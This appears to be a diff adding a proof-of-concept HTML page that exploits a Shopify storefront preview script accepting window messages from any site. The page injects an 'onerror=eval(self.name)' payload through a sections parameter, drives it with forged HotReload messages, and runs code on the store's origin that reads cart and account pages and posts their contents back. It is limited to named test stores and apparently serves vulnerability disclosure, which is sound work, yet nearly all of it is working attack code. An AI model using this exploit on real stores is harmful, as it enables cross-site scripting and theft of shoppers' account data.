@@ -1,0 +1,42 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>zq-3332 test page</title>
+<h3>Security test page (own dev stores only)</h3>
+<p>Demonstrates: the storefront preview script accepts a window message from any site. Address fragment: #STORE,THEMEID,attack|control,preview|direct,PATH</p>
+<button id="go" style="font-size:20px;padding:12px">Open the store</button>
+<pre id="log" style="white-space:pre-wrap"></pre>
+<script>
+const [store, theme, mode, step, path = ''] = location.hash.slice(1).split(',');
+const log = s => document.getElementById('log').textContent += s + '\n';
+if (!/^xenoids-sh4-[abc]$/.test(store)) { log('own test stores only'); throw 1; }
+const origin = 'https://' + store + '.myshopify.com', base = origin + '/' + path;
+// runs on the store's origin, taken from the window name
+const CODE = '(' + (async () => {
+  if (self.zqran) return; self.zqran = 1;
+  const o = opener, say = x => o.postMessage({ zq: x }, '*');
+  say('script runs on ' + document.domain);
+  alert(document.domain);
+  for (const u of ['/cart.js', '/account?view=zq']) {
+    const r = await fetch(u); const t = await r.text();
+    say(u + ' -> ' + r.status + ' ' + r.url + ' ' + (new DOMParser().parseFromString(t, 'text/html').querySelector('main,body').textContent.replace(/\s+/g, ' ').slice(0, 300)));
+  }
+}).toString() + ')()';
+const P = mode === 'control' ? '<i>zqcontrol</i>' : '<img src=x onerror=eval(self.name)>';
+let done = 0;
+addEventListener('message', e => { if (e.origin === origin && e.data && e.data.zq) { done = 1; log('message from ' + e.origin + ': ' + e.data.zq); } });
+document.getElementById('go').onclick = () => {
+  const target = base + '?sections=' + encodeURIComponent(P) + '&x;sections';
+  const w = window.open(step === 'direct' ? target : base + '?preview_theme_id=' + theme, CODE);
+  const wait = step === 'direct' ? 0 : 4000;
+  if (wait) setTimeout(() => { w.location = target; }, wait);
+  log('store window opened');
+  let n = 0;
+  const t = setInterval(() => {
+    if (done || ++n > 6) return clearInterval(t);
+    w.postMessage({ type: 'StorefrontMessage::HotReload', payload: {
+      version: '1', themeId: theme, type: 'update', sync: 'remote', key: 'sections/zq.liquid',
+      payload: { sectionNames: ['header'] } } }, origin);
+  }, wait + 2500);
+};
+</script>
